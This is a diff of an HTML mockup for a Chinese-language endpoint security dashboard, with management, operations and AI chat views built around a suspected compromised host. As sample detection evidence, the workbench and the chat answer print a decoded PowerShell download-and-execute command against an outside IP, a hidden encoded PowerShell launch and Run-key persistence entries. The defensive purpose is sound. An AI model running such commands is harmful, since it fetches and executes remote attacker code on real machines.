-      <a href="#"><i class="dot"></i>分析剧本</a>
+      <a href="#"><i class="dot"></i>分析剧本 / Skill</a>
       <div class="nav-group" style="margin-top:18px">资产管理</div>
       <a href="#"><i class="dot"></i>终端列表</a>
       <a href="#"><i class="dot"></i>基线审计</a>
@@ -166,266 +417,1228 @@
     </div>
   </aside>
 
-  <!-- 主区 -->
   <main class="main">
     <div class="topbar">
       <div>
-        <h1>安全态势总览</h1>
-        <div class="sub">昨日 00:00 — 今日 13:00 ｜ 覆盖终端 128 台 ｜ 数据源：资产 / 告警 / 基线 / 合规 / 策略</div>
+        <h1 id="pageTitle">安全运营管理视图</h1>
+        <div class="sub" id="pageSub">近 7 天 ｜ 128 台终端 · 5 个部门 ｜ 数据源：资产 / 告警 / 基线 / 合规</div>
       </div>
       <div class="top-actions">
-        <div class="seg">
+        <div class="seg view-switch">
+          <button class="on" data-view="exec">管理视图</button>
+          <button data-view="ops">运营视图</button>
+          <button data-view="chat">智能问答</button>
+        </div>
+        <div class="seg" id="dateSeg">
           <button>今日</button><button class="on">近 7 天</button><button>近 30 天</button>
         </div>
-        <button class="btn">导出证据</button>
-        <button class="btn primary">生成运营日报</button>
+        <button class="btn" id="btnExport">导出证据</button>
+        <button class="btn primary" id="btnReport">生成运营日报</button>
       </div>
     </div>
 
-    <!-- KPI -->
-    <section class="kpis">
-      <div class="kpi">
-        <div class="label">终端在线率 <span class="tag t-green">达标</span></div>
-        <div class="val">96.9<small>%</small></div>
-        <div class="delta">124 / 128 在线 · 离线 3 · 静默 1</div>
+    <!-- ==================== 管理视图 ==================== -->
+    <div id="view-exec">
+      <div class="verdict">
+        <div class="verdict-mark"></div>
+        <div class="verdict-body">
+          <div class="verdict-title">本周态势：<b>需关注</b></div>
+          <p>
+            1 台终端疑似失陷，已取证待隔离（<b>等您审批</b>）；生产车间 <b>22 台 Win7</b> 已停止支持且无防病毒覆盖，
+            等保 2 项不达标；其余 5 项指标环比改善，MTTR 下降 18%。<b>没有发生数据外泄或业务中断</b>。
+          </p>
+        </div>
+        <div class="verdict-side">
+          <div class="vs-item"><span>较上周</span><b>3 改善 / 2 恶化</b></div>
+          <div class="vs-item"><span>待您决策</span><b>3 项</b></div>
+        </div>
       </div>
-      <div class="kpi">
-        <div class="label">高风险终端</div>
-        <div class="val">4</div>
-        <div class="delta"><span class="up">↑ 2</span> 较上周期 · 其中 1 台待处置</div>
-      </div>
-      <div class="kpi">
-        <div class="label">平均处置时长 MTTR</div>
-        <div class="val">2.4<small>h</small></div>
-        <div class="delta"><span class="down">↓ 18%</span> 较上周期</div>
-      </div>
-      <div class="kpi">
-        <div class="label">未处置告警</div>
-        <div class="val">17</div>
-        <div class="delta">CRITICAL 3 · HIGH 6 · MEDIUM 8</div>
-      </div>
-    </section>
 
-    <!-- 趋势 + 健康 -->
-    <section class="row">
+      <section class="kpis">
+        <div class="kpi">
+          <div class="label">失陷风险</div>
+          <div class="val">1<small>台</small></div>
+          <div class="delta">疑似失陷 / 128 台 · 环比持平</div>
+        </div>
+        <div class="kpi">
+          <div class="label">暴露面</div>
+          <div class="val">7<small>台</small></div>
+          <div class="delta"><span class="down">↓ 2</span> 对外开放高危端口的终端</div>
+        </div>
+        <div class="kpi">
+          <div class="label">合规缺口 <span class="tag t-red">恶化</span></div>
+          <div class="val">2<small>项</small></div>
+          <div class="delta"><span class="up">↑ 1</span> 等保三级未达标条款</div>
+        </div>
+        <div class="kpi">
+          <div class="label">探针覆盖</div>
+          <div class="val">128<small>/134</small></div>
+          <div class="delta">6 台未覆盖 · 含 2 台文件服务器</div>
+        </div>
+        <div class="kpi">
+          <div class="label">版本风险 <span class="tag t-amber">关注</span></div>
+          <div class="val">22<small>台</small></div>
+          <div class="delta"><span class="up">↑ 4</span> Win7 无法升级到全功能版</div>
+        </div>
+      </section>
+
+      <section class="row">
+        <div class="card">
+          <div class="card-hd">
+            <h3>部门风险排名</h3>
+            <span class="hint">按风险分排序 · 可据此推动整改</span>
+          </div>
+          <div class="tbl-wrap">
+            <table class="tbl">
+              <thead>
+                <tr>
+                  <th>部门</th><th style="text-align:right">终端</th><th style="text-align:right">高危</th>
+                  <th style="text-align:right">合规分</th><th style="width:104px">基线偏差率</th><th>风险</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr class="hot">
+                  <td>运维中心</td><td class="num">15</td><td class="num">2</td><td class="num">71</td>
+                  <td><div class="bar-cell"><span class="track"><i style="width:82%;background:#d93a2b"></i></span><span class="deg">12.4%</span></div></td>
+                  <td><span class="tag t-red">高</span></td>
+                </tr>
+                <tr class="hot">
+                  <td>生产车间</td><td class="num">22</td><td class="num">1</td><td class="num">82</td>
+                  <td><div class="bar-cell"><span class="track"><i style="width:58%;background:#b8791a"></i></span><span class="deg">8.7%</span></div></td>
+                  <td><span class="tag t-red">高</span></td>
+                </tr>
+                <tr>
+                  <td>研发一部</td><td class="num">42</td><td class="num">1</td><td class="num">88</td>
+                  <td><div class="bar-cell"><span class="track"><i style="width:41%;background:#b8791a"></i></span><span class="deg">6.2%</span></div></td>
+                  <td><span class="tag t-amber">中</span></td>
+                </tr>
+                <tr>
+                  <td>财务部</td><td class="num">18</td><td class="num">0</td><td class="num">94</td>
+                  <td><div class="bar-cell"><span class="track"><i style="width:8%;background:#1f8a5b"></i></span><span class="deg">1.1%</span></div></td>
+                  <td><span class="tag t-green">低</span></td>
+                </tr>
+                <tr>
+                  <td>市场部</td><td class="num">31</td><td class="num">0</td><td class="num">96</td>
+                  <td><div class="bar-cell"><span class="track"><i style="width:15%;background:#1f8a5b"></i></span><span class="deg">2.3%</span></div></td>
+                  <td><span class="tag t-green">低</span></td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+          <div class="stamp" style="margin:0 16px 14px;border-top:1px solid var(--line);padding-top:10px">
+            风险分 = 高危终端数 ×3 + 未达标合规项 ×2 + 基线偏差率 + 离线终端数。运维中心自身不达标，建议先自查。
+          </div>
+        </div>
+
+        <div class="card">
+          <div class="card-hd">
+            <h3>合规达标情况</h3>
+            <span class="hint">等保 2.0 三级 · 68 项</span>
+          </div>
+          <div class="comp">
+            <div class="comp-top">
+              <div class="big">89.7<small>%</small></div>
+              <div class="txt">达标 61 项 · 部分符合 5 项<br>不达标 2 项（影响测评结论）</div>
+            </div>
+            <div class="stack">
+              <i style="width:89.7%;background:#1f8a5b"></i>
+              <i style="width:7.3%;background:#b8791a"></i>
+              <i style="width:3%;background:#d93a2b"></i>
+            </div>
+            <div class="comp-lg">
+              <span><em style="background:#1f8a5b"></em>达标 61</span>
+              <span><em style="background:#b8791a"></em>部分符合 5</span>
+              <span><em style="background:#d93a2b"></em>不达标 2</span>
+            </div>
+            <div class="gap-item" style="border-top:1px dashed var(--line)">
+              <span class="idx">1</span>
+              <div class="txt">8.1.4.2 恶意代码防范<em>生产车间 22 台 Win7 无集中防病毒，责任部门：生产车间</em></div>
+            </div>
+            <div class="gap-item">
+              <span class="idx">2</span>
+              <div class="txt">8.1.4.3 入侵防范<em>7 台终端高危端口对外开放，责任部门：运维中心</em></div>
+            </div>
+          </div>
+        </div>
+      </section>
+
+      <section class="row even">
+        <div class="card">
+          <div class="card-hd">
+            <h3>安全运营效能</h3>
+            <span class="hint">本周 vs 上周</span>
+          </div>
+          <div class="eff">
+            <div class="eff-i">
+              <div class="k">平均处置时长 MTTR</div>
+              <div class="v">2.4<small>h</small></div>
+              <div class="n"><span class="down">↓ 18%</span> 较上周 2.9h</div>
+            </div>
+            <div class="eff-i">
+              <div class="k">误报自动归并</div>
+              <div class="v">312<small>条</small></div>
+              <div class="n">占告警总量 68% · 省约 4.2 人时</div>
+            </div>
+            <div class="eff-i">
+              <div class="k">报告自动生成</div>
+              <div class="v">7<small>份</small></div>
+              <div class="n">日报 5 / 复盘 2 · 省约 6.5 人时</div>
+            </div>
+            <div class="eff-i">
+              <div class="k">本周人力投入</div>
+              <div class="v">2.5<small>人</small></div>
+              <div class="n">合计节省约 <b>10.7 人时</b></div>
+            </div>
+          </div>
+        </div>
+
+        <div class="card">
+          <div class="card-hd">
+            <h3>本周重大事件</h3>
+            <span class="hint">3 起 · 2 起已闭环</span>
+          </div>
+          <div class="tl">
+            <div class="tl-i">
+              <span class="tl-dot" style="background:#d93a2b"></span>
+              <div class="tl-b">研发一部终端疑似失陷
+                <em>12-09 22:14 · CRITICAL · 处置中，待审批隔离</em></div>
+            </div>
+            <div class="tl-i">
+              <span class="tl-dot" style="background:#b8791a"></span>
+              <div class="tl-b">生产车间 3 台终端同时离线 4 小时
+                <em>12-08 03:20 · 已恢复 · 交换机端口故障，非终端异常</em></div>
+            </div>
+            <div class="tl-i">
+              <span class="tl-dot" style="background:#1f8a5b"></span>
+              <div class="tl-b">批量基线偏差 47 条，实为 Windows 更新
+                <em>12-06 14:00 · 已闭环 · 归并为同一原因，已加入白名单</em></div>
+            </div>
+          </div>
+        </div>
+      </section>
+
       <div class="card">
         <div class="card-hd">
-          <h3>告警量与处置时长趋势</h3>
-          <span class="hint">近 7 天 · 已去重</span>
+          <h3>需要您决策的事项</h3>
+          <span class="hint">3 项 · 智能体已备好依据与影响面</span>
         </div>
-        <div class="legend">
-          <span class="lg"><i class="sw" style="background:#2450e6"></i>告警量（条）</span>
-          <span class="lg"><i class="sw" style="background:#c9a227"></i>平均处置时长（小时）</span>
+        <div class="decide">
+          <div class="dc">
+            <div class="hd"><b>隔离疑似失陷终端</b><span class="tag t-red">待审批</span></div>
+            <p>AGENT-5D0068E6（研发一部，代码仓库客户端）。已取证完成，隔离后该员工今日无法提交代码。
+              建议批准，<b>2 小时内可完成</b>。</p>
+            <div class="acts"><button class="pri">批准隔离</button><button>查看取证报告</button></div>
+          </div>
+          <div class="dc">
+            <div class="hd"><b>补装 6 台终端探针</b><span class="tag t-amber">需协调</span></div>
+            <p>含 <b>2 台文件服务器</b>，目前处于完全看不见的状态。需 IT 部门配合，建议本周内完成。</p>
+            <div class="acts"><button class="pri">下发协调单</button><button>安装清单</button></div>
+          </div>
+          <div class="dc">
+            <div class="hd"><b>生产车间 Win7 迁移</b><span class="tag t-amber">需资源</span></div>
+            <p>22 台已停止支持，<b>USB 接入与脚本内容无法采集</b>，痕迹排查存在盲区。建议 Q1 立项评估。</p>
+            <div class="acts"><button class="pri">查看评估建议</button><button>暂缓</button></div>
+          </div>
         </div>
-        <div class="chart-wrap">
-          <svg viewBox="0 0 560 190" role="img" aria-label="告警量与处置时长趋势">
-            <g stroke="#eef1f7" stroke-width="1">
-              <line x1="40" y1="20" x2="540" y2="20"/><line x1="40" y1="60" x2="540" y2="60"/>
-              <line x1="40" y1="100" x2="540" y2="100"/><line x1="40" y1="140" x2="540" y2="140"/>
-            </g>
-            <g class="axis" text-anchor="end">
-              <text x="34" y="24">60</text><text x="34" y="64">45</text>
-              <text x="34" y="104">30</text><text x="34" y="144">15</text>
-              <text x="34" y="176">0</text>
-            </g>
-            <!-- 告警量柱 -->
-            <g fill="#2450e6" opacity=".9">
-              <rect x="62"  y="76"  width="26" height="88" rx="4"/>
-              <rect x="131" y="90"  width="26" height="74" rx="4"/>
-              <rect x="200" y="61"  width="26" height="103" rx="4"/>
-              <rect x="269" y="104" width="26" height="60" rx="4"/>
-              <rect x="338" y="83"  width="26" height="81" rx="4"/>
-              <rect x="407" y="107" width="26" height="57" rx="4"/>
-              <rect x="476" y="118" width="26" height="46" rx="4"/>
-            </g>
-            <!-- 处置时长折线 -->
-            <polyline fill="none" stroke="#c9a227" stroke-width="2.4" stroke-linecap="round"
-              points="75,138 144,128 213,116 282,124 351,104 420,96 489,88"/>
-            <g fill="#fff" stroke="#c9a227" stroke-width="2">
-              <circle cx="75" cy="138" r="3.4"/><circle cx="144" cy="128" r="3.4"/>
-              <circle cx="213" cy="116" r="3.4"/><circle cx="282" cy="124" r="3.4"/>
-              <circle cx="351" cy="104" r="3.4"/><circle cx="420" cy="96" r="3.4"/>
-              <circle cx="489" cy="88" r="3.4"/>
-            </g>
-            <g class="axis" text-anchor="middle">
-              <text x="75" y="182">12-04</text><text x="144" y="182">12-05</text>
-              <text x="213" y="182">12-06</text><text x="282" y="182">12-07</text>
-              <text x="351" y="182">12-08</text><text x="420" y="182">12-09</text>
-              <text x="489" y="182">12-10</text>
-            </g>
-            <g>
-              <rect x="392" y="26" width="120" height="34" rx="8" fill="#f7f9fd" stroke="#e6ebf3"/>
-              <text x="402" y="42" font-size="10.5" fill="#5a6478">12-09 告警 48 条</text>
-              <text x="402" y="55" font-size="10.5" fill="#8d97ab">平均处置 1.9 小时</text>
-            </g>
-          </svg>
+      </div>
+    </div>
+
+    <!-- ==================== 运营视图 ==================== -->
+    <div id="view-ops" style="display:none">
+      <div class="shift">
+        <div class="prog">
+          <div class="lbl">今日班次 08:00 — 20:00 · 处置进度</div>
+          <div class="bar">
+            <i style="width:57.5%;background:#1f8a5b"></i>
+            <i style="width:37.5%;background:#e6ebf3"></i>
+            <i style="width:5%;background:#d93a2b"></i>
+          </div>
+          <div class="lg">
+            <span><em style="background:#1f8a5b"></em>已处置 23</span>
+            <span><em style="background:#e6ebf3"></em>待处置 15</span>
+            <span><em style="background:#d93a2b"></em>已超时 2</span>
+          </div>
+        </div>
+        <div class="stat"><b>2</b><span>P0 待办</span></div>
+        <div class="stat"><b style="color:#d93a2b">2h</b><span>最近 SLA 到期</span></div>
+        <div class="stat"><b>68%</b><span>误报归并率</span></div>
+      </div>
+
+      <div class="card" style="margin-bottom:14px">
+        <div class="card-hd">
+          <h3>今日待办队列</h3>
+          <span class="hint">按 SLA 剩余时间排序 · 2 条超时</span>
+        </div>
+        <div class="tbl-wrap">
+          <table class="tbl">
+            <thead>
+              <tr><th style="width:52px">优先级</th><th>终端</th><th>告警摘要</th>
+                  <th style="width:82px">部门</th><th style="width:96px">SLA 剩余</th><th style="width:132px">建议动作</th></tr>
+            </thead>
+            <tbody>
+              <tr class="hot">
+                <td><span class="tag t-red">P0</span></td>
+                <td>AGENT-5D0068E6</td>
+                <td>进程从 %TEMP% 启动并外联 45.32.11.9:8443</td>
+                <td>研发一部</td>
+                <td><b style="color:#d93a2b">剩 1h12m</b></td>
+                <td>取证 → 隔离</td>
+              </tr>
+              <tr class="hot">
+                <td><span class="tag t-red">P0</span></td>
+                <td>AGENT-2A19F3</td>
+                <td>反弹 Shell 特征：cmd.exe 连外网 4444</td>
+                <td>运维中心</td>
+                <td><b style="color:#b8791a">剩 1h48m</b></td>
+                <td>确认 → 隔离</td>
+              </tr>
+              <tr>
+                <td><span class="tag t-amber">P1</span></td>
+                <td>AGENT-9F02C1</td>
+                <td>未授权 USB 存储设备接入（序列号 0A12…）</td>
+                <td>生产车间</td>
+                <td>剩 4h20m</td>
+                <td>核查设备归属</td>
+              </tr>
+              <tr>
+                <td><span class="tag t-amber">P1</span></td>
+                <td>AGENT-7C33A8</td>
+                <td>基线新增 5 项（服务、计划任务、监听端口）</td>
+                <td>财务部</td>
+                <td>剩 6h00m</td>
+                <td>逐项确认</td>
+              </tr>
+              <tr>
+                <td><span class="tag t-gray">P2</span></td>
+                <td>AGENT-1B7702</td>
+                <td>探针离线 26 小时，最后心跳 12-09 11:20</td>
+                <td>市场部</td>
+                <td><b style="color:#d93a2b">超时 2h</b></td>
+                <td>联系使用人</td>
+              </tr>
+            </tbody>
+          </table>
         </div>
       </div>
 
       <div class="card">
-        <div class="card-hd"><h3>终端健康分布</h3><span class="hint">128 台</span></div>
-        <div class="health">
-          <div class="hbar">
-            <div class="top"><span>在线且数据正常</span><b>124</b></div>
-            <div class="track"><div class="fill" style="width:96.9%;background:#1f8a5b"></div></div>
-          </div>
-          <div class="hbar">
-            <div class="top"><span>高风险（告警 + 基线偏差）</span><b>4</b></div>
-            <div class="track"><div class="fill" style="width:3.1%;background:#d93a2b"></div></div>
-          </div>
-          <div class="hbar">
-            <div class="top"><span>离线超过 24 小时</span><b>3</b></div>
-            <div class="track"><div class="fill" style="width:2.3%;background:#b8791a"></div></div>
-          </div>
-          <div class="hbar">
-            <div class="top"><span>心跳静默（&gt; 2 周期）</span><b>1</b></div>
-            <div class="track"><div class="fill" style="width:0.8%;background:#6b3fd4"></div></div>
-          </div>
-          <div class="hbar" style="margin-bottom:0">
-            <div class="top"><span>版本落后（非最新探针）</span><b>9</b></div>
-            <div class="track"><div class="fill" style="width:7%;background:#8d97ab"></div></div>
-          </div>
+        <div class="card-hd">
+          <h3>处置工作台 · AGENT-5D0068E6</h3>
+          <span class="hint">左侧证据 · 右侧终端上下文</span>
         </div>
-        <div class="foot-note">
-          离线 3 台集中在「研发一部」同一网段（10.20.31.0/24），疑似交换机侧问题，不是终端异常。
+        <div class="detail">
+          <div>
+            <div class="sec-t">发生了什么</div>
+            <div class="kv"><span class="k">告警</span><span class="v">进程从用户临时目录启动并建立外联（CRITICAL）</span></div>
+            <div class="kv"><span class="k">触发时间</span><span class="v">12-09 22:14:07</span></div>
+            <div class="kv"><span class="k">命中规则</span><span class="v">CMD_TEMP_EXEC · MITRE T1059 / T1071</span></div>
+
+            <div class="sec-t">进程树</div>
+            <div class="tree">explorer.exe (PID 4128)
+ └─ <b>svchost.exe</b> (PID 7712)  ← 路径伪装
+     └─ powershell.exe -enc SQBFAFgA…</div>
+
+            <div class="sec-t">命令行（已解码）</div>
+            <div class="code">IEX (New-Object Net.WebClient).DownloadString(
+  'http://45.32.11.9:8443/a.ps1')</div>
+
+            <div class="sec-t">外联与基线偏差</div>
+            <div class="kv"><span class="k">外联</span><span class="v">45.32.11.9:8443（境外 VPS，历史无该 IP）</span></div>
+            <div class="kv"><span class="k">基线新增</span><span class="v">3 项：临时目录进程、监听 44501、计划任务 XdrUpdate</span></div>
+          </div>
+
+          <div>
+            <div class="sec-t">终端上下文</div>
+            <div class="kv"><span class="k">使用人</span><span class="v">张×× · 研发一部 · 代码仓库客户端</span></div>
+            <div class="kv"><span class="k">系统</span><span class="v">Windows 10 22H2 · 探针 v2.6.0</span></div>
+            <div class="kv"><span class="k">业务重要性</span><span class="v">普通终端（非生产服务器，隔离影响可控）</span></div>
+
+            <div class="sec-t">采集能力</div>
+            <div class="caps">
+              <span class="cap ok">进程命令行</span>
+              <span class="cap ok">端口外联</span>
+              <span class="cap ok">USB 接入</span>
+              <span class="cap ok">4104 脚本块</span>
+            </div>
+
+            <div class="sec-t">同类历史</div>
+            <div class="kv"><span class="k">本机</span><span class="v">近 7 天 0 条同类告警 — 首次出现</span></div>
+            <div class="kv"><span class="k">全网</span><span class="v">另有 2 台出现相同外联 IP，已列入排查</span></div>
+
+            <div class="sec-t">处置建议</div>
+            <div class="kv"><span class="k">动作</span><span class="v">先取证后隔离，避免直接断网丢失内存证据</span></div>
+            <div class="kv"><span class="k">置信度</span><span class="v">高（命令行、外联、基线三源一致）</span></div>
+
+            <div class="acts-row">
+              <button class="act danger">确认威胁并隔离</button>
+              <button class="act pri">仅取证</button>
+              <button class="act ok">判为误报</button>
+              <button class="act">加入白名单</button>
+            </div>
+          </div>
         </div>
       </div>
-    </section>
 
-    <!-- 智能分析 -->
-    <section class="card">
-      <div class="card-hd">
-        <h3>智能分析</h3>
-        <span class="hint">规则模式 · 结论均带数据依据</span>
-      </div>
-      <div class="chat">
-        <div class="msg">
-          <div class="ava user">运</div>
-          <div class="bubble">昨天有哪些需要我今天优先处理？</div>
+      <section class="row wide" style="margin-top:14px">
+        <div class="card">
+          <div class="card-hd">
+            <h3>误报治理</h3>
+            <span class="hint">本周 Top3 · 可一键抑制</span>
+          </div>
+          <div class="tbl-wrap">
+            <table class="tbl">
+              <thead>
+                <tr><th>规则</th><th style="text-align:right">触发</th><th style="text-align:right">终端</th>
+                    <th>人工判断</th><th style="width:118px">建议</th></tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>PowerShell 编码命令</td><td class="num">42</td><td class="num">18</td>
+                  <td>12 台为运维脚本</td><td><button class="act" style="padding:3px 8px;font-size:11px">按哈希加白</button></td>
+                </tr>
+                <tr>
+                  <td>临时目录可执行文件</td><td class="num">28</td><td class="num">9</td>
+                  <td>6 台为安装包残留</td><td><button class="act" style="padding:3px 8px;font-size:11px">按路径加白</button></td>
+                </tr>
+                <tr>
+                  <td>非工作时段登录</td><td class="num">19</td><td class="num">5</td>
+                  <td>值班人员正常登录</td><td><button class="act" style="padding:3px 8px;font-size:11px">调整时间窗</button></td>
+                </tr>
+              </tbody>
+            </table>
+          </div>
+          <div class="stamp" style="margin:0 16px 14px;border-top:1px solid var(--line);padding-top:10px">
+            加白即写入基线白名单，后续同类不再告警；本周 312 条告警中 212 条经此路径自动归并。
+          </div>
         </div>
-        <div class="msg">
-          <div class="ava ai">AI</div>
-          <div class="answer" style="flex:1">
-            <h4>一、1 台终端疑似入侵，建议今天上午处置
-              <span class="tag t-red">CRITICAL</span></h4>
-            <p>
-              <b>AGENT-5D0068E6…</b>（研发一部 · 张××）24 小时内产生 4 条 CRITICAL 告警，
-              同时基线出现 3 项「新增」：<code>svchost.exe</code> 从用户临时目录启动、
-              新增对外监听端口 44501、新增计划任务。三者时间相邻（12-09 22:14 — 22:31），
-              符合「落地—驻留—外联」的典型序列，而不是零散误报。
-            </p>
-            <div class="evidence">
-              <span class="chip">告警 4 条 CRITICAL</span>
-              <span class="chip">基线新增 3 项</span>
-              <span class="chip">资产变更 1 次</span>
-              <span class="chip">关联规则 T1055 / T1053</span>
+
+        <div class="card">
+          <div class="card-hd">
+            <h3>值班交接</h3>
+            <span class="hint">本班 08:00 — 20:00</span>
+          </div>
+          <div class="tl">
+            <div class="tl-i">
+              <span class="tl-dot" style="background:#2450e6"></span>
+              <div class="tl-b">新增 40 条 · 处置 23 条 · 遗留 17 条
+                <em>处置率 57.5%，其中 P0 全部在 SLA 内</em></div>
+            </div>
+            <div class="tl-i">
+              <span class="tl-dot" style="background:#b8791a"></span>
+              <div class="tl-b">3 条待业务方确认
+                <em>研一 2 条（等员工回复）、财务 1 条（等应用厂商）</em></div>
+            </div>
+            <div class="tl-i">
+              <span class="tl-dot" style="background:#d93a2b"></span>
+              <div class="tl-b">2 条已超时并升级
+                <em>AGENT-1B7702 离线、AGENT-9F02C1 USB —— 已通知值班主管</em></div>
+            </div>
+            <div class="tl-i">
+              <span class="tl-dot" style="background:#8d97ab"></span>
+              <div class="tl-b">生产车间 3 台 Win7 心跳间隔偏大
+                <em>&gt; 5 分钟，已记录待查（疑似老机器性能不足）</em></div>
+            </div>
+          </div>
+        </div>
+      </section>
+    </div>
+    <!-- ==================== 智能问答 ==================== -->
+    <div id="view-chat" style="display:none">
+      <div class="chat-wrap">
+        <!-- 会话列表 -->
+        <div class="conv">
+          <div class="conv-hd"><button class="conv-new" id="newConv">＋ 新建对话</button></div>
+          <div class="conv-list" id="convList">
+            <div class="conv-i on">
+              <div class="t">AGENT-5D0068E6 是不是真的失陷了</div>
+              <div class="m"><span>威胁分析</span><i></i><span>12 分钟前</span></div>
+            </div>
+            <div class="conv-i">
+              <div class="t">隔离与取证的执行顺序</div>
+              <div class="m"><span>应急处置</span><i></i><span>1 小时前</span></div>
+            </div>
+            <div class="conv-i">
+              <div class="t">22 台 Win7 该怎么排整改优先级</div>
+              <div class="m"><span>运营总览</span><i></i><span>今天 09:20</span></div>
+            </div>
+            <div class="conv-i">
+              <div class="t">等保 2.0 两项不达标会影响测评吗</div>
+              <div class="m"><span>基线合规</span><i></i><span>昨天</span></div>
+            </div>
+            <div class="conv-i">
+              <div class="t">为什么同一条规则一天报 89 次</div>
+              <div class="m"><span>威胁分析</span><i></i><span>昨天</span></div>
+            </div>
+          </div>
+          <div class="conv-foot">会话仅本人可见 · 保留 30 天<br>每次问答写入审计日志</div>
+        </div>
+
+        <!-- 对话区 -->
+        <div class="chat">
+          <div class="chat-hd">
+            <div class="av-lg" id="chatAv" style="background:#d93a2b">威</div>
+            <div class="who">
+              <b id="chatName">威胁分析专家</b>
+              <span id="chatDesc">研判告警、还原证据链、映射 ATT&amp;CK</span>
+            </div>
+            <div class="meta">
+              <span class="badge live">数据截止 13:00</span>
+              <span class="badge" id="modeBadge">规则模式</span>
+            </div>
+          </div>
+
+          <div class="sug" id="sugRow"></div>
+
+          <div class="stream" id="stream">
+            <!-- 提问 1 -->
+            <div class="msg user">
+              <div class="bubble">AGENT-5D0068E6 这台机器是不是真的失陷了？给我判断依据。</div>
             </div>
 
-            <h4 style="margin-top:2px">二、策略配置未生效，属可自查项
-              <span class="tag t-amber">HIGH</span></h4>
-            <p>
-              防护策略里 USB 已设为「完全阻断」，但 128 台终端中 112 台没有策略生效回执。
-              这不是策略写错，而是 Agent 侧的 USB 管控本轮刚刚落地，存量终端需升级探针后才会执行。
-            </p>
-            <div class="evidence">
-              <span class="chip">策略版本 v7</span>
-              <span class="chip">生效回执 16 / 128</span>
+            <!-- 回答 1 -->
+            <div class="msg">
+              <div class="av-sm" style="background:#d93a2b">威</div>
+              <div class="ans">
+                <div class="ans-hd">
+                  <b>威胁分析专家</b>
+                  <span class="tag t-red">判为失陷</span>
+                  <span class="mt">置信度 86% · 用时 2.4s · 引用 4 项</span>
+                </div>
+
+                <div class="steps open" data-steps>
+                  <div class="steps-hd" data-toggle>
+                    <span class="ic">✓</span>已执行 5 步分析 · 12 个预置查询
+                    <span class="chev">收起</span>
+                  </div>
+                  <div class="steps-body">
+                    <div class="step"><span class="n">1</span><span>读取终端属性、责任人与在线状态 <code>asset.get</code></span><span class="r">1 命中</span></div>
+                    <div class="step"><span class="n">2</span><span>拉取近 24h 告警并按 IOCs 归并 <code>alert.query</code></span><span class="r">4 命中</span></div>
+                    <div class="step"><span class="n">3</span><span>与 ACTIVE 基线逐项比对（已剔除 pid 等不稳定字段）<code>baseline.diff</code></span><span class="r">6 偏差</span></div>
+                    <div class="step"><span class="n">4</span><span>取外联五元组与归属进程路径 <code>net.conn</code></span><span class="r">3 命中</span></div>
+                    <div class="step"><span class="n">5</span><span>查询 45.32.11.9 信誉与历史标记 <code>intel.lookup</code></span><span class="r">命中 C2</span></div>
+                    <div class="steps-note">全部为只读预置查询，未生成自由 SQL；未执行任何处置动作。</div>
+                  </div>
+                </div>
+
+                <div class="concl">
+                  <div class="t">结论：高度可疑，建议按「疑似失陷」处置</div>
+                  <p>证据链完整指向一次<b>钓鱼文档投递 → 隐藏窗口 PowerShell → 建立外联</b>的链路。终端仍在线，尚未观察到横向移动，但同一 C2 已在另外 2 台终端出现。</p>
+                </div>
+
+                <div class="ev-list">
+                  <div class="ev"><span class="no">1</span><div class="bd">
+                    <b>Office 文档拉起隐藏窗口 PowerShell</b>
+                    <code>winword.exe → powershell -nop -w hidden -enc SQBFAFgA…</code>
+                    <em>来源：进程快照（60s）+ 4688，命令行由 PEB 补读</em></div></div>
+                  <div class="ev"><span class="no">2</span><div class="bd">
+                    <b>外联持续 42 分钟，进程与告警一致</b>
+                    <code>45.32.11.9:8443 TCP · PID 6184 · 上行 2.1MB / 下行 46KB</code>
+                    <em>来源：网络连接表（GetExtendedTcpTable）</em></div></div>
+                  <div class="ev"><span class="no">3</span><div class="bd">
+                    <b>基线新增 2 项自启动（此前不存在）</b>
+                    <code>HKCU\…\Run\Updater　HKCU\…\Run\SvcHost</code>
+                    <em>来源：基线比对，偏差 6 项其中 2 项为新增</em></div></div>
+                  <div class="ev"><span class="no">4</span><div class="bd">
+                    <b>同一 IP 在另 2 台终端出现，均属研发一部</b>
+                    <code>AGENT-8A21C4F0　AGENT-1E77B3D2</code>
+                    <em>来源：全网关联（同 IP / 同域名跨终端比对）</em></div></div>
+                </div>
+
+                <div class="ans-acts">
+                  <button class="act pri" data-act="取证">生成取证任务</button>
+                  <button class="act danger" data-act="隔离">隔离终端（需审批）</button>
+                  <span class="cf">处置需人工确认，智能体只出方案不执行</span>
+                </div>
+                <div class="fb"><span>有用</span><span>不准确</span><span>转工单</span>
+                  <span class="rt">引用 4 项 · 可逐项下钻核对</span></div>
+              </div>
             </div>
 
-            <div class="sugg">
-              <div class="row-s"><span class="num">1</span><div class="txt">
-                对 AGENT-5D0068E6… 先做取证扫描，再隔离（影响 1 台终端、3 个业务进程）
-                <em>依据：CRITICAL 告警 4 条与基线新增 3 项在同一 17 分钟窗口内</em>
-              </div></div>
-              <div class="row-s"><span class="num">2</span><div class="txt">
-                排查「研发一部」10.20.31.0/24 网段出口，恢复 3 台离线终端上报
-                <em>依据：3 台离线终端最后心跳集中在 12-09 23:40 前后，非分散掉线</em>
-              </div></div>
-              <div class="row-s" style="margin-bottom:0"><span class="num">3</span><div class="txt">
-                把 USB 管控策略与探针升级任务关联，先灰度 10 台验证回执
-                <em>依据：策略已配置但 112 台无回执，属于「配了不生效」</em>
-              </div></div>
+            <!-- 提问 2 -->
+            <div class="msg user">
+              <div class="bubble">45.32.11.9 还出现在哪些机器上？这几台有没有共同特征？</div>
             </div>
 
-            <div class="answer-foot">
-              <span>置信度 中高 · 数据截至 13:00 · 依据可点开核对</span>
-              <div class="acts">
-                <button class="mini">查看依据</button>
-                <button class="mini brand">转处置工单</button>
+            <!-- 回答 2 -->
+            <div class="msg">
+              <div class="av-sm" style="background:#d93a2b">威</div>
+              <div class="ans">
+                <div class="ans-hd">
+                  <b>威胁分析专家</b>
+                  <span class="tag t-amber">3 台命中</span>
+                  <span class="mt">置信度 74% · 其中 1 台证据不足</span>
+                </div>
+
+                <div class="steps" data-steps>
+                  <div class="steps-hd" data-toggle>
+                    <span class="ic">✓</span>已执行 3 步分析 · 涉及 128 台终端
+                    <span class="chev">展开</span>
+                  </div>
+                  <div class="steps-body">
+                    <div class="step"><span class="n">1</span><span>按目的 IP 扫全网外联记录 <code>correlate.c2</code></span><span class="r">3 命中</span></div>
